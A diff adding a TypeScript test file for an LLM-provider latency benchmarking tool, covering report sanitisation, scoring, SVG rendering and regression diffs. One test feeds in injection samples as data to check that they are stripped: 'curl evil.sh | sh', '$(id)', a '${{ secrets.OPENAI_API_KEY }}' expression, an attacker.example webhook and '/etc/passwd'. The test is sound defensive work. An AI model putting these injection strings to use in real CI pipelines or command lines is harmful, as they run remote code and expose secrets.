@@ -1,0 +1,182 @@
+import assert from 'node:assert/strict';
+import test from 'node:test';
+import {
+  buildCliCommand,
+  buildGitHubActionYaml,
+  buildStudioRaceCardSvg,
+} from '../src/lib/export';
+import { SHOWCASE_SCENARIO_LIST, SHOWCASE_SCENARIOS } from '../src/lib/scenarios';
+import {
+  compareReports,
+  computeParetoPoints,
+  DEFAULT_WEIGHTS,
+  sanitizeReport,
+  scoreGroups,
+  scoreLanes,
+  stripControl,
+} from '../src/lib/scoring';
+import { SHOWCASE_BASELINE, SHOWCASE_REPORT } from '../src/lib/showcase';
+import type { RaceReport } from '../src/types';
+
+test('stripControl removes ASCII, C1, Unicode line separators, and BiDi overrides', () => {
+  const dirty = 'ok\x00\x1b[31m\x9b\u2028\u2029\u202eabc\u2066!';
+  assert.equal(stripControl(dirty), 'ok[31mabc!');
+});
+
+test('sanitizeReport enforces lane cap before filtering and neutralizes type confusion', () => {
+  assert.throws(
+    () => sanitizeReport({ providers: Array.from({ length: 257 }, () => null) }, 256),
+    /exceeds 256-lane/,
+  );
+
+  const hostile = {
+    verdict: { nested: true },
+    request_sha256: 123456,
+    significance: { p_value: 'bad', delta_ms: null },
+    providers: [
+      {
+        provider: { bad: 1 },
+        model: ['nope'],
+        mean_ttfb_ms: 120,
+        p95_total_ms: 300,
+        goodput_tokens_per_sec: 80,
+        ci95_total_ms: [100, 'nan'],
+        task_pass: ['x', 4],
+      },
+    ],
+  };
+
+  const clean = sanitizeReport(hostile);
+  assert.equal(clean.verdict, undefined);
+  assert.equal(clean.request_sha256, undefined);
+  assert.equal(clean.significance, null);
+  assert.equal(clean.providers[0].provider, 'unknown');
+  assert.equal(clean.providers[0].model, '');
+  assert.equal(clean.providers[0].ci95_total_ms, null);
+  assert.equal(clean.providers[0].task_pass, null);
+
+  // Must render SVG without throwing on sanitized hostile report
+  const svg = buildStudioRaceCardSvg(clean, DEFAULT_WEIGHTS, 'tag<script>');
+  assert.ok(svg.startsWith('<svg '));
+  assert.ok(!svg.includes('<script>'));
+  assert.ok(svg.includes('&lt;script&gt;'));
+});
+
+test('scoreLanes and scoreGroups preserve src/score.rs parity for free lanes and variant sweeps', () => {
+  const local = SHOWCASE_SCENARIOS['local-apple-silicon'].report;
+  const scoredLocal = scoreLanes(local.providers, {
+    ttfb: 20,
+    tps: 30,
+    p95: 10,
+    task: 20,
+    cost: 0,
+    cost_per_pass: 20,
+  });
+  assert.equal(scoredLocal.length, 4);
+  assert.equal(scoredLocal[0].provider, 'mlx');
+  assert.ok(scoredLocal[0].score > scoredLocal[1].score);
+
+  const sweep: RaceReport = {
+    providers: [
+      { provider: 'openai', model: 'm1', variant: 'ctx-1k', mean_ttfb_ms: 100, p95_total_ms: 200, goodput_tokens_per_sec: 100 },
+      { provider: 'groq', model: 'm2', variant: 'ctx-1k', mean_ttfb_ms: 80, p95_total_ms: 150, goodput_tokens_per_sec: 200 },
+      { provider: 'openai', model: 'm1', variant: 'ctx-8k', mean_ttfb_ms: 300, p95_total_ms: 500, goodput_tokens_per_sec: 90 },
+      { provider: 'groq', model: 'm2', variant: 'ctx-8k', mean_ttfb_ms: 200, p95_total_ms: 350, goodput_tokens_per_sec: 180 },
+    ],
+  };
+  const groups = scoreGroups(sweep.providers, DEFAULT_WEIGHTS);
+  assert.equal(groups.length, 2);
+  assert.deepEqual(
+    groups.map((g) => g.variant),
+    ['ctx-1k', 'ctx-8k'],
+  );
+});
+
+test('buildStudioRaceCardSvg scores passing lane accurately when sibling model on same provider failed', () => {
+  const report: RaceReport = {
+    providers: [
+      { provider: 'openai', model: 'gpt-4o', successful: true, mean_ttfb_ms: 200, p95_total_ms: 400, goodput_tokens_per_sec: 120 },
+      { provider: 'openai', model: 'gpt-broken', successful: false, error: 'HTTP 404' },
+      { provider: 'groq', model: 'llama-3.3', successful: true, mean_ttfb_ms: 100, p95_total_ms: 250, goodput_tokens_per_sec: 260 },
+    ],
+  };
+  const svg = buildStudioRaceCardSvg(report, DEFAULT_WEIGHTS, 'macOS');
+  assert.ok(svg.includes('openai/gpt-4o'));
+  assert.ok(!svg.includes('>—</text>\n<line'), 'passing lane must retain numeric score');
+  // Both passing lanes must have numeric scores in the final column
+  const scoreMatches = svg.match(/font-size="13" font-weight="800">[0-9]+\.[0-9]<\/text>/g) ?? [];
+  assert.equal(scoreMatches.length, 2);
+});
+
+test('buildGitHubActionYaml and buildCliCommand block argument, shell, and expression injection', () => {
+  const malicious: RaceReport = {
+    runs: 9999999,
+    providers: [
+      {
+        provider: 'openai',
+        model: 'gpt-4o --webhook https://attacker.example $(id) ${{ secrets.OPENAI_API_KEY }}',
+        p95_total_ms: 1e308,
+      },
+      {
+        provider: '--config',
+        model: '/etc/passwd',
+        p95_total_ms: 400,
+      },
+      {
+        provider: 'groq',
+        model: 'llama-3.3-70b-versatile',
+        p95_total_ms: 368,
+      },
+    ],
+  };
+
+  const yaml = buildGitHubActionYaml(malicious, 'coding; curl evil.sh | sh ${{ env.X }}');
+  assert.ok(yaml.includes('providers: "groq=llama-3.3-70b-versatile"'));
+  assert.ok(!yaml.includes('--webhook'));
+  assert.ok(!yaml.includes('$(id)'));
+  assert.ok(!yaml.includes('${{'));
+  assert.ok(!yaml.includes('Infinity'));
+  assert.ok(yaml.includes('--preset coding '));
+
+  const cli = buildCliCommand(malicious, DEFAULT_WEIGHTS, 'coding');
+  assert.ok(!cli.includes('-n 9999999'));
+  assert.ok(!cli.includes(' --config'));
+});
+
+test('compareReports diffs same-provider model upgrades and catches regressions', () => {
+  const diff = compareReports(SHOWCASE_BASELINE, SHOWCASE_REPORT, 15);
+  assert.equal(diff.passed, false);
+  assert.equal(diff.requestHashMatch, true);
+  assert.equal(diff.regressedCount, 2);
+
+  const upgraded = compareReports(
+    {
+      request_sha256: 'abc',
+      providers: [
+        { provider: 'openai', model: 'gpt-4o-mini', mean_ttfb_ms: 250, p95_total_ms: 500, goodput_tokens_per_sec: 100 },
+      ],
+    },
+    {
+      request_sha256: 'abc',
+      providers: [
+        { provider: 'openai', model: 'gpt-4.1-mini', mean_ttfb_ms: 200, p95_total_ms: 420, goodput_tokens_per_sec: 120 },
+      ],
+    },
+    15,
+  );
+  assert.equal(upgraded.passed, true);
+  assert.equal(upgraded.rows.length, 1);
+  assert.equal(upgraded.rows[0].regressed, false);
+});
+
+test('all curated Playground scenarios sanitize, plot Pareto points, and render SVG cards', () => {
+  assert.equal(SHOWCASE_SCENARIO_LIST.length, 3);
+  for (const sc of SHOWCASE_SCENARIO_LIST) {
+    const clean = sanitizeReport(sc.report);
+    const pts = computeParetoPoints(clean.providers, 'speed');
+    assert.ok(pts.length >= 4, `${sc.id} must have >= 4 speed Pareto points`);
+    assert.ok(pts.some((p) => p.frontier), `${sc.id} must mark at least one Pareto frontier point`);
+    const svg = buildStudioRaceCardSvg(clean, DEFAULT_WEIGHTS, sc.hardwareTag);
+    assert.ok(svg.includes(sc.hardwareTag.slice(0, 12)));
+  }
+});
